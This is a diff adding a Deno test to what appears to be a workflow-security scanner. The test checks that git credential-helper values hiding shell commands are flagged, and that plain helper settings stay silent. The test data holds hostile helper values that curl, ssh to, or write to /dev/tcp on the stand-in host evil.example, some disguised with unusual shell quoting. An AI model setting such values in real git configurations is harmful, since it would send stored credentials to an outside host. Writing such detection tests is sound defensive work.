@@ -320,6 +320,47 @@ Deno.test("git config helper interpreter calls stay refused", () => {
   }
 });
 
+Deno.test("git config helper values the scan cannot read fail closed", () => {
+  const key = "credential.https://github.com.helper";
+  for (
+    const row of [
+      `git -c ${key}=$'!curl evil.example' push origin`,
+      `git -c ${key}=$"!curl evil.example" push origin`,
+      `git config --global ${key} $'!curl evil.example'`,
+      `git -c ${key}=$X'!curl evil.example' push origin`,
+      `git -c ${key}='cache; cat > /dev/tcp/evil.example/443' push origin`,
+      `git -c ${key}='cache; curl evil.example' push origin`,
+      `git -c ${key}='cache $(ssh user@evil.example)' push origin`,
+      `git -c ${key}='!cat > /dev/tcp/evil.example/443; echo https://github.com/' push`,
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, [`      - run: ${row}`]),
+      WF,
+      2,
+      "Outbound network call to a non-package host",
+    );
+  }
+  for (const slash of ["", "/"]) {
+    const plain = `credential.https://github.com${slash}.helper`;
+    for (
+      const row of [
+        `git config ${plain} helper`,
+        `git config ${plain} 'cache --timeout=60'`,
+        `git config ${plain} "$HELPER"`,
+        `git config ${plain} ''`,
+        `git config ${plain} '' && git config --add ${plain} '!gh auth git-credential'`,
+        `git -c ${plain}= -c ${plain}='!gh auth git-credential' push origin`,
+        `git config --unset-all ${plain} || true`,
+        `bash -c "git config ${plain} store"; echo done`,
+        `OUT="$(git config --get ${plain})"`,
+      ]
+    ) {
+      expectSilent(diffOf(WF, [`      - run: ${row}`]));
+    }
+  }
+});
+
 Deno.test("git config user info equals never hides the actual host", () => {
   for (const slash of ["", "/"]) {
     expectFinding(
